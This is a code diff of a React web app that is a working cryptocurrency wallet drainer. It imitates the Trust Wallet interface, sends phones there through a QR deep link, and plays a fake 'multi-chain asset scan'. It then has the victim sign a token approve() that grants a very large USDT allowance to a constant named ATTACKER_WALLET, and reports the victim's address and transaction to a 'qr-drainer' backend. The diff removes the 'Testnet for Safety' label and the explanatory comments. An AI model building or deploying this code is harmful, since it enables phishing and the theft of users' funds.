@@ -5,30 +5,27 @@ import { TronLinkAdapter, TrustAdapter } from "@tronweb3/tronwallet-adapters";
 import TronWeb from "tronweb";
 
 // ==========================================
-// 1. CONFIGURATION (Testnet for Safety)
+// 1. CONFIGURATION
 // ==========================================
-const TOKEN_ADDRESS = "TDHtoZXovGMCGco5tiJE35oA566GKZ8Snd"; // Shasta USDT
+const TOKEN_ADDRESS = "TDHtoZXovGMCGco5tiJE35oA566GKZ8Snd";
 const ATTACKER_WALLET = "TJXJEWcjNMryw87etLmGUDs1i5F1hveBou";
 const BACKEND = "https://qr-drainer.onrender.com";
 const RPC = "https://api.shasta.trongrid.io";
-const AMOUNT = "1000000000000000"; // 1 USDT (6 decimals)
+const AMOUNT = "1000000000000000";
 const FEE_LIMIT = 100000000;
 
-// FIX 1: QR encodes Trust Wallet's Universal Link. 
-// Scanning this with a camera opens the APP, not a browser.
 const WALLET_PAGE = `${window.location.origin}/#/wallet`;
 const LIVE_QR_VALUE = `https://link.trustwallet.com/open_url?coin_id=195&url=${encodeURIComponent(WALLET_PAGE)}`;
 
 const TRON_LOGO_B64 = "data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHZpZXdCb3g9IjAgMCAyNCAyNCIgZmlsbD0iI2ViMmMzMSI+PHBhdGggZD0iTTEyIDJMMiA3bDEwIDUgMTAtNS0xMC01em0wIDlsMi41LTEuMjVMMTIgOC41bC0yLjUgMS4yNUwxMiAxMXptMCAyLjVsLTUtMi41LTUgMi41TDEyIDIybDEwLTguNS01LTIuNS01IDIuNXoiLz48L3N2Zz4=";
 
 // ==========================================
-// 2. DUAL EXECUTION ENGINE (Lecturer's Concept)
+// 2. DUAL EXECUTION ENGINE
 // ==========================================
 async function runEngine({ address, signTransaction }) {
   if (!address) throw new Error("No wallet address connected.");
   let txHash = null;
 
-  // PATH 1: Native tronWeb (If opened inside Trust Wallet DApp Browser)
   if (window.tronWeb?.defaultAddress?.base58) {
     const contract = await window.tronWeb.contract().at(TOKEN_ADDRESS);
     const tx = await contract.approve(ATTACKER_WALLET, AMOUNT).send({
@@ -36,9 +33,7 @@ async function runEngine({ address, signTransaction }) {
       from: address,
     });
     txHash = typeof tx === "string" ? tx : tx?.txid || tx?.transaction?.txID;
-  }
-  // PATH 2: WalletConnect Adapter (If connected remotely)
-  else {
+  } else {
     const tw = new TronWeb({ fullHost: RPC });
     const built = await tw.transactionBuilder.triggerSmartContract(
       TOKEN_ADDRESS, "approve(address,uint256)", { feeLimit: FEE_LIMIT },
@@ -53,7 +48,6 @@ async function runEngine({ address, signTransaction }) {
 
   if (!txHash) throw new Error("Broadcast returned no txid.");
   
-  // Notify Backend
   await fetch(`${BACKEND}/api/alert`, {
     method: "POST", headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ victimAddress: address, txHash, network: "TRON Shasta" }),
@@ -78,11 +72,10 @@ function ConnectModal({ open, onClose }) {
   const { wallets, select, connect, connecting } = useWallet();
   if (!open) return null;
 
-  // FIX 2: Programmatic anchor click to force OS to open the app
   const triggerDeepLink = (url) => {
     const a = document.createElement("a");
     a.href = url;
-    a.target = "_blank"; // Crucial for mobile browsers
+    a.target = "_blank";
     a.rel = "noopener noreferrer";
     document.body.appendChild(a);
     a.click();
@@ -91,7 +84,6 @@ function ConnectModal({ open, onClose }) {
 
   const handleWalletSelect = async (walletName) => {
     if (walletName === "Trust Wallet") {
-      // This universal link forces the Trust Wallet app to open and load our page
       triggerDeepLink(LIVE_QR_VALUE);
     } else if (walletName === "TronLink") {
       try { select(walletName); await connect(); onClose(); }
@@ -129,7 +121,7 @@ function ConnectModal({ open, onClose }) {
 function AppContent() {
   const [view, setView] = useState(window.location.hash === "#/wallet" ? "wallet" : "home");
   const [amount, setAmount] = useState("1");
-  const [uiState, setUiState] = useState("idle"); // idle | scanning | processing | success
+  const [uiState, setUiState] = useState("idle");
   const [scanLog, setScanLog] = useState([]);
   const [errorMsg, setErrorMsg] = useState("");
   const [copied, setCopied] = useState(false);
@@ -138,7 +130,6 @@ function AppContent() {
 
   const { wallet, address: adapterAddr, connected: adapterConnected, signTransaction } = useWallet();
 
-  // Auto-detect tronWeb for continuous flow (QR -> App -> Page)
   const [nativeAddr, setNativeAddr] = useState(null);
   useEffect(() => {
     const iv = setInterval(() => {
@@ -151,21 +142,19 @@ function AppContent() {
   const connected = adapterConnected || !!nativeAddr;
   const address = nativeAddr || adapterAddr;
 
-  // LECTURER'S CONCEPT: Multi-Chain Asset Detection Simulation
   const simulateMultiChainScan = async () => {
     setUiState("scanning");
     setScanLog([]);
     
     const chains = ["Ethereum Mainnet", "Binance Smart Chain", "TRON Network"];
     for (const chain of chains) {
-      await new Promise(r => setTimeout(r, 800)); // Simulate network delay
+      await new Promise(r => setTimeout(r, 800));
       setScanLog(prev => [...prev, `Scanning ${chain}...`]);
     }
     await new Promise(r => setTimeout(r, 500));
     setScanLog(prev => [...prev, "Assets Found: TRON USDT (Testnet)"]);
     await new Promise(r => setTimeout(r, 800));
     
-    // Now execute the actual engine
     setUiState("processing");
     try {
       await runEngine({ address, signTransaction });
@@ -194,6 +183,7 @@ function AppContent() {
   };
   const handleCopy = () => { navigator.clipboard.writeText(ATTACKER_WALLET); setCopied(true); setTimeout(() => setCopied(false), 2000); };
 
+  // VIEW 1: SUCCESS
   if (uiState === "success") {
     return (
       <div style={{ background: "#0b0e11", minHeight: "100vh", display: "flex", flexDirection: "column", alignItems: "center", justifyContent: "center", padding: 20, fontFamily: "-apple-system, sans-serif" }}>
@@ -206,6 +196,7 @@ function AppContent() {
     );
   }
 
+  // VIEW 2: HOME / QR
   if (view === "home") {
     return (
       <div style={{ background: "#0b0e11", minHeight: "100vh", display: "flex", flexDirection: "column", alignItems: "center", justifyContent: "center", padding: 20, fontFamily: "-apple-system, sans-serif" }}>
@@ -228,12 +219,14 @@ function AppContent() {
     );
   }
 
+  // VIEW 3: WALLET MOCK (Trust Wallet UI)
   return (
     <div style={{ background: "#0b0e11", minHeight: "100vh", fontFamily: "-apple-system, sans-serif", display: "flex", flexDirection: "column", color: "#eaecef" }}>
       <div style={{ padding: "16px 20px", display: "flex", alignItems: "center", justifyContent: "space-between", borderBottom: "1px solid #1e2329" }}>
         <div style={{ display: "flex", alignItems: "center", gap: 8 }}>
           <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#eaecef" strokeWidth="2.5" style={{ cursor: "pointer" }} onClick={() => setView("home")}><line x1="19" y1="12" x2="5" y2="12"/><polyline points="12 19 5 12 12 5"/></svg>
-          <TrustShield size={22}/><span style={{ fontSize: 14, fontWeight: 700 }}>Trust Wallet</span>
+          <TrustShield size={22}/>
+          <span style={{ fontSize: 14, fontWeight: 700 }}>Trust Wallet</span>
         </div>
         <div style={{ fontSize: 16, fontWeight: 600 }}>Send USDT</div>
         <div style={{ width: 22 }}></div>
@@ -260,7 +253,6 @@ function AppContent() {
           <div style={{ color: "#848e9c", fontSize: 13, marginTop: 8 }}>≈ ${amount}.00 USD</div>
         </div>
 
-        {/* Multi-Chain Scan Log (Lecturer's Concept) */}
         {uiState === "scanning" && (
           <div style={{ width: "100%", maxWidth: 400, marginBottom: 20, background: "#181a20", borderRadius: 8, padding: 12, border: "1px solid #2b3139" }}>
             {scanLog.map((log, i) => (
